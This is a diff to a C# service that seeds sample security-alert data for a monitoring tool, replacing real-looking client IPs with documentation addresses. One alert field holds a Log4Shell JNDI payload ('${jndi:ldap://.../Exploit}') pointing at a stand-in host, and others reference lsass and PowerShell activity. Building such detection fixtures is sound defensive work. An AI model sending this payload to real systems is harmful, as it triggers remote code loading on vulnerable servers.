@@ -137,7 +137,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
         // 1. Authentic OpenSSH Break-in / Brute Force Logs (Loghub real records)
         if (loadAll || string.Equals(datasetId, "ssh_bruteforce", StringComparison.OrdinalIgnoreCase))
         {
-            var sshIps = new[] { "173.234.31.186", "218.92.0.189", "61.177.172.13", "222.186.190.11", "195.154.60.101" };
+            var sshIps = new[] { "198.51.100.11", "198.51.100.12", "198.51.100.13", "198.51.100.14", "198.51.100.15" };
             var users = new[] { "root", "admin", "guest", "oracle", "postgres", "test", "deploy", "ubuntu" };
 
             for (int i = 0; i < 15; i++)
@@ -170,11 +170,11 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Payment-Gateway-API",
                 Environment = "Production",
-                ClientIp = "195.123.24.11",
+                ClientIp = "203.0.113.21",
                 RequestPath = "/api/v1/checkout",
                 HttpMethod = "POST",
                 StatusCode = 400,
-                PayloadSanitized = "POST /api/v1/checkout User-Agent: ${jndi:ldap://195.123.24.11:1389/Exploit} CVE-2021-44228",
+                PayloadSanitized = "POST /api/v1/checkout User-Agent: ${jndi:ldap://203.0.113.21:1389/Exploit} CVE-2021-44228",
                 TimestampUtc = now.AddMinutes(-18)
             });
 
@@ -185,7 +185,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Core-Banking-Web",
                 Environment = "Production",
-                ClientIp = "185.220.101.5",
+                ClientIp = "203.0.113.22",
                 RequestPath = "/orders/submit.action",
                 HttpMethod = "POST",
                 StatusCode = 403,
@@ -200,7 +200,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Customer-Portal-API",
                 Environment = "Production",
-                ClientIp = "185.220.101.5",
+                ClientIp = "203.0.113.23",
                 RequestPath = "/search",
                 HttpMethod = "GET",
                 StatusCode = 403,
@@ -215,7 +215,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "File-Manager-Microservice",
                 Environment = "Production",
-                ClientIp = "45.33.32.156",
+                ClientIp = "203.0.113.24",
                 RequestPath = "/download",
                 HttpMethod = "GET",
                 StatusCode = 403,
@@ -230,7 +230,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Domain-Controller-01",
                 Environment = "Production",
-                ClientIp = "10.0.0.45",
+                ClientIp = "192.0.2.45",
                 RequestPath = "C:\\Windows\\System32\\lsass.exe",
                 HttpMethod = "WINAPI",
                 StatusCode = 0,
@@ -280,7 +280,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Storage-Share-NAS-01",
                 Environment = "Production",
-                ClientIp = "192.168.1.105",
+                ClientIp = "192.0.2.105",
                 RequestPath = "C:\\Share\\Finance\\$canary_token_financial_2026.docx",
                 HttpMethod = "SMB",
                 StatusCode = 0,
@@ -295,7 +295,7 @@ public sealed class DatasetIngestionService : IDatasetIngestionService
                 Severity = "Critical",
                 ApplicationName = "Endpoint-Agent-W11-42",
                 Environment = "Production",
-                ClientIp = "192.168.1.142",
+                ClientIp = "192.0.2.142",
                 RequestPath = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
                 HttpMethod = "CLI",
                 StatusCode = 0,
